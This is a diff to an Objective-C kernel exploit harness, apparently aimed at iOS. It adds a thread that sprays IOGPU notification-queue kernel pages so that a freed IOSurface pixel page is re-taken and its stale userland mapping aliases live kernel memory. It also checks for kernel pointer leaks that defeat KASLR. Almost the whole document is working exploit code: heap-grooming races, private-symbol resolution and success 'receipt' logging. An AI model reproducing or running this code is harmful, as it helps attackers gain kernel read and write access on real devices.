@@ -47,6 +47,7 @@
 #import <dlfcn.h>
 #import <fcntl.h>
 #import <mach/mach.h>
+#import <mach/mach_init.h>
 #import <pthread.h>
 #import <signal.h>
 #import <setjmp.h>
@@ -57,12 +58,18 @@
 #import <time.h>
 #import <unistd.h>
 
-#define P198_BUILD   @"p198-fieldreflect-v3-samezone"
+#define P198_BUILD   @"p198-fieldreflect-v4-mergedhunt"
 #define P198_ATTEMPTS 3
 #define P198_SECONDS  10
 #define P198_RACERS    4
 #define P198_ROUNDS   12
 #define P198_SOCKETS  2048
+#define P198_NQ_MAX    300   /* the p197 v3 crash-safety cap */
+
+/* v4: the NQ kernel-page churn (ported from p197/p195 — sel-14 scalar ABI,
+   0x1fd/0x1c = exactly one 16K kernel page with a userland RW mapping). */
+#define P198_SEL_NQ_CREATE 14
+#define P198_NQ_MARK_BASE  0xC980000000000000ull   /* distinct from the 0xC198 surface-magic family */
 
 /* per-thread fault guards (the p194 v4 law: one jmp_buf per racer) */
 static __thread sigjmp_buf p198_jmp;
@@ -91,6 +98,24 @@ static p198_base_t    p198_sfBase;
 static p198_sz_t      p198_sfAllocSz, p198_sfW, p198_sfH, p198_sfBPR, p198_sfBPE;
 static p198_copyval_t p198_sfCopyVal;
 static p198_fileport_t p198_fileport;
+
+/* v4: IOKit for the NQ churn (the p197 ABI port) */
+typedef mach_port_t p198_io_service_t;
+typedef mach_port_t p198_io_connect_t;
+typedef kern_return_t (*p198_ioopen_t)(p198_io_service_t, task_t, uint32_t, p198_io_connect_t *);
+typedef kern_return_t (*p198_call_t)(p198_io_connect_t, uint32_t, const uint64_t *, uint32_t,
+                                     void *, size_t, void *, uint32_t *, void *, size_t *);
+typedef CFDictionaryRef (*p198_match_t)(const char *);
+typedef p198_io_service_t (*p198_getsvc_t)(mach_port_t, CFDictionaryRef);
+typedef kern_return_t (*p198_objrel_t)(p198_io_service_t);
+typedef kern_return_t (*p198_ioclose_t)(p198_io_connect_t);
+static p198_match_t   p198_match;
+static p198_getsvc_t  p198_getsvc;
+static p198_objrel_t  p198_objrel;
+static p198_ioclose_t p198_ioclose;
+static p198_ioopen_t  p198_ioopen;
+static p198_call_t    p198_call;
+static mach_port_t   *p198_mainPort;
 
 static CFDictionaryRef p198_surf_dict(void) {
     int32_t w = 64, h = 64, bpe = 4, bpr = w * 4, as = w * h * 4; /* 0x4000 */
@@ -283,6 +308,49 @@ static void *p198_r3(void *u) {
     return NULL;
 }
 
+/* v4: the NQ kernel-page churn — ported from p197's R3 (ABI proven by
+   p195 on this SKU). ONE persistent IOGPU connection, continuous
+   exact-one-16K-page notification-queue creates marked at +0x100 and
+   +0x800 (clear of the IODataQueue header). If a freed zombie PIXEL page
+   is re-taken by an NQ allocation, the stale mapping shows the 0xC980
+   marker — the KERNEL-PAGE REBIND receipt: the surface's userland mapping
+   aliases a live kernel data-queue page (read AND write channel into
+   kernel-shared memory). Capped at P198_NQ_MAX for the p197-v3
+   crash-safety law; the connection is closed by the tap. */
+struct p198_nq_shared { atomic_bool stop; p198_io_connect_t uc; _Atomic uint64_t made, fail; };
+static void *p198_r4(void *u) {
+    struct p198_nq_shared *ns = (struct p198_nq_shared *)u;
+    if (!p198_getsvc || !p198_ioopen || !p198_call) { ns->uc = 0; return NULL; }
+    p198_io_service_t svc = p198_getsvc(*p198_mainPort, p198_match("IOGPU"));
+    p198_io_connect_t uc = 0;
+    if (!svc || p198_ioopen(svc, mach_task_self_, 1, &uc) != 0 || !uc) {
+        if (svc) p198_objrel(svc);
+        ns->uc = 0;
+        return NULL;
+    }
+    p198_objrel(svc);
+    ns->uc = uc;
+    uint64_t seq = 0;
+    while (!atomic_load(&ns->stop) && seq < P198_NQ_MAX) {
+        uint64_t in[2] = { 0x1fd, 0x1c };
+        struct { uint64_t mem; uint32_t id; uint32_t pad; } out;
+        size_t osz = sizeof out;
+        memset(&out, 0, sizeof out);
+        if (p198_call(uc, P198_SEL_NQ_CREATE, in, 2, NULL, 0, NULL, NULL, &out, &osz) != 0 || !out.mem) {
+            atomic_fetch_add(&ns->fail, 1);
+            usleep(2000);
+            continue;
+        }
+        volatile uint64_t *w = (volatile uint64_t *)(uintptr_t)out.mem;
+        uint64_t mark = P198_NQ_MARK_BASE | (uint64_t)(seq & 0xffff);
+        w[0x100 / 8] = mark;
+        w[0x800 / 8] = mark;
+        seq++;
+        atomic_fetch_add(&ns->made, 1);
+    }
+    return NULL;
+}
+
 @implementation P198ZombieFieldReflect
 
 + (NSString *)tap {
@@ -332,10 +400,20 @@ static void *p198_r3(void *u) {
     p198_sfBPE     = (p198_sz_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetBytesPerElement");
     p198_sfCopyVal = (p198_copyval_t)dlsym(RTLD_DEFAULT, "IOSurfaceCopyValue");
     p198_fileport  = (p198_fileport_t)dlsym(RTLD_DEFAULT, "fileport_makeport");
-    L([NSString stringWithFormat:@"dlsym: create=%d getid=%d lookup=%d base=%d alloc=%d w=%d h=%d bpr=%d bpe=%d copyval=%d fileport=%d",
+    void *iokit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY);
+    p198_match   = (p198_match_t)dlsym(iokit, "IOServiceMatching");
+    p198_getsvc  = (p198_getsvc_t)dlsym(iokit, "IOServiceGetMatchingService");
+    p198_objrel  = (p198_objrel_t)dlsym(iokit, "IOObjectRelease");
+    p198_ioclose = (p198_ioclose_t)dlsym(iokit, "IOServiceClose");
+    p198_ioopen  = (p198_ioopen_t)dlsym(iokit, "IOServiceOpen");
+    p198_call    = (p198_call_t)dlsym(iokit, "IOConnectCallMethod");
+    p198_mainPort = (mach_port_t *)dlsym(iokit, "kIOMainPortDefault");
+    if (!p198_mainPort) p198_mainPort = (mach_port_t *)dlsym(iokit, "kIOMasterPortDefault");
+    L([NSString stringWithFormat:@"dlsym: create=%d getid=%d lookup=%d base=%d alloc=%d w=%d h=%d bpr=%d bpe=%d copyval=%d fileport=%d iokit=%d",
         p198_sfCreate != NULL, p198_sfGetID != NULL, p198_sfLookup != NULL, p198_sfBase != NULL,
         p198_sfAllocSz != NULL, p198_sfW != NULL, p198_sfH != NULL, p198_sfBPR != NULL,
-        p198_sfBPE != NULL, p198_sfCopyVal != NULL, p198_fileport != NULL]);
+        p198_sfBPE != NULL, p198_sfCopyVal != NULL, p198_fileport != NULL,
+        (p198_match && p198_getsvc && p198_ioopen && p198_call) ? 1 : 0]);
     if (!p198_sfCreate || !p198_sfGetID || !p198_sfLookup || !p198_sfBase) {
         L(@"STOP: symbol resolution failed");
         if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
@@ -481,12 +559,13 @@ static void *p198_r3(void *u) {
         return log;
     }
 
-    /* ---- S2: the reflection hunt — v3 runs BOTH churn classes ----
-       sockets+fileports (generic zones, the pixel channel) AND the r3
-       same-zone thread (varied-dim surface creation — the ONLY churn that
-       can refill the freed inner struct's kalloc_type zone, per the v2
-       device law of zero flips under socket-only churn). */
-    L([NSString stringWithFormat:@"--- S2: reflection hunt (sid=%u held; %d rounds; socks + same-zone surface churn) ---",
+    /* ---- S2: the reflection hunt — v4 runs ALL THREE churn classes ----
+       sockets+fileports (generic zones), the r3 same-zone thread (varied-dim
+       surfaces — the inner-struct refill channel), AND the r4 NQ thread
+       (exact-one-16K-page kernel data queues — the PIXEL-channel kernel-page
+       reclaim, the p197 lane merged in). One held object, every reclaim
+       class we own competing for its freed memory simultaneously. */
+    L([NSString stringWithFormat:@"--- S2: reflection hunt (sid=%u held; %d rounds; socks + surfaces + NQ kernel pages) ---",
        zsid, P198_ROUNDS]);
     struct p198_churn_shared cs;
     atomic_store(&cs.stop, false);
@@ -496,7 +575,12 @@ static void *p198_r3(void *u) {
     pthread_attr_init(&ca2);
     pthread_attr_set_qos_class_np(&ca2, QOS_CLASS_USER_INITIATED, 0);
     pthread_create(&tch, &ca2, p198_r3, &cs);
-    int receipt = 0, refillReceipt = 0;
+    struct p198_nq_shared ns;
+    atomic_store(&ns.stop, false);
+    ns.made = 0; ns.fail = 0; ns.uc = 0;
+    pthread_t tnq;
+    pthread_create(&tnq, &ca2, p198_r4, &ns);
+    int receipt = 0, refillReceipt = 0, nqReceipt = 0;
     for (int r = 0; r < P198_ROUNDS && !receipt; r++) {
         int sockOK = 0;
         for (int i = 0; i < P198_SOCKETS; i++) {
@@ -522,6 +606,14 @@ static void *p198_r3(void *u) {
             if (!firstQ) { firstQ = q; firstOff = off; }
             if (p198_band(q)) band++;
         }
+        /* v4: NQ kernel-page reclaim check — the p197 lane merged in. An NQ
+           marker at +0x100/+0x800 means a kernel data-queue page re-took the
+           freed pixel page: the surface mapping now aliases LIVE kernel-shared
+           memory (read AND write channel). */
+        uint64_t q100 = 0, q800 = 0;
+        p198_rq((volatile uint64_t *)((uint8_t *)zbase + 0x100), &q100);
+        p198_rq((volatile uint64_t *)((uint8_t *)zbase + 0x800), &q800);
+        int nqMark = ((q100 >> 48) == 0xC980) || ((q800 >> 48) == 0xC980);
         /* v3: decode the pixel-magic identity — our captured sid's magic
            (zombie leftover) vs another surface's magic (live tenant) vs
            non-magic (foreign/kernel content). */
@@ -532,16 +624,18 @@ static void *p198_r3(void *u) {
             pixId = [NSString stringWithFormat:@"other-surface magic sid=%llu",
                      (unsigned long long)(firstQ & 0xFFFFFFull)];
         else pixId = [NSString stringWithFormat:@"non-magic 0x%016llx", (unsigned long long)firstQ];
-        L([NSString stringWithFormat:@"round %d: churn=%d socks +%llu surf; fields%@ pixelNZ=%d pixelBand=%d pixel[0]=%@",
+        L([NSString stringWithFormat:@"round %d: churn=%d socks +%llu surf +%llu nq; fields%@ pixelNZ=%d pixelBand=%d pixel[0]=%@%@",
            r, sockOK, (unsigned long long)atomic_load(&cs.made),
-           changed ? @" CHANGED" : @" same", nz, band, pixId]);
+           (unsigned long long)atomic_load(&ns.made),
+           changed ? @" CHANGED" : @" same", nz, band, pixId,
+           nqMark ? @"  *** NQ-MARKER PRESENT ***" : @""]);
         if (changed)
             L([p198_field_line("now", &now) stringByAppendingString:
                [NSString stringWithFormat:@"   (capture id=%u alloc=%zu w=%zu h=%zu bpr=%zu bpe=%zu)",
                 cap.id, cap.alloc, cap.w, cap.h, cap.bpr, cap.bpe]]);
         if (kptr) {
             receipt = 1;
-            L([NSString stringWithFormat:@"=== RECEIPT: reflected field '%s' = 0x%llx — kernel pointer through "
+            L([NSString stringWithFormat:@"=== KPTR RECEIPT: reflected field '%s' = 0x%llx — kernel pointer through "
                @"the public getters on a freed object. KASLR-prong leak (NOT hasKread; kread32 gate).",
                which, (unsigned long long)kv]);
             if (p198_sfCopyVal) {
@@ -549,6 +643,14 @@ static void *p198_r3(void *u) {
                 L([NSString stringWithFormat:@"  CopyValue(AllocSize) now -> %@", v ? ((__bridge NSString *)v) : @"(nil)"]);
                 if (v) CFRelease(v);
             }
+        } else if (nqMark) {
+            nqReceipt = 1;
+            receipt = 1;
+            L([NSString stringWithFormat:@"=== NQ-REBIND RECEIPT: kernel data-queue marker (0x%016llx / 0x%016llx) "
+               @"read through the surface's stale userland mapping — the freed PIXEL page was re-taken by a LIVE "
+               @"kernel NQ allocation. The mapping aliases kernel-shared memory: read AND write channel into "
+               @"kernel-side pages demonstrated (NOT hasKread; kread32 gate).",
+               (unsigned long long)q100, (unsigned long long)q800]);
         } else if (band) {
             receipt = 1;
             L([NSString stringWithFormat:@"=== PIXEL-BAND RECEIPT: kernel-band qword in the pixel mapping at +0x%03zx "
@@ -563,10 +665,13 @@ static void *p198_r3(void *u) {
     }
     atomic_store(&cs.stop, true);
     pthread_join(tch, NULL);
-    if (!receipt && !refillReceipt)
-        L(@"no field flip and no kernel-band content across all rounds even with same-zone surface churn — "
-          @"the captured object was a LIVE recycle whose backing the kernel owns outright. Honest negative; "
-          @"re-tap re-rolls.");
+    atomic_store(&ns.stop, true);
+    pthread_join(tnq, NULL);
+    if (ns.uc) p198_ioclose(ns.uc);
+    if (!receipt && !refillReceipt && !nqReceipt)
+        L(@"no field flip, no NQ marker, and no kernel-band content across all rounds even with all three "
+          @"churn classes — the captured object was a LIVE recycle whose backing the kernel owns outright. "
+          @"Honest negative; re-tap re-rolls.");
 
     CFRelease(zombie);
     L(@"hasKread=NO. Panic = receipt (pull the .ips before re-tap).");
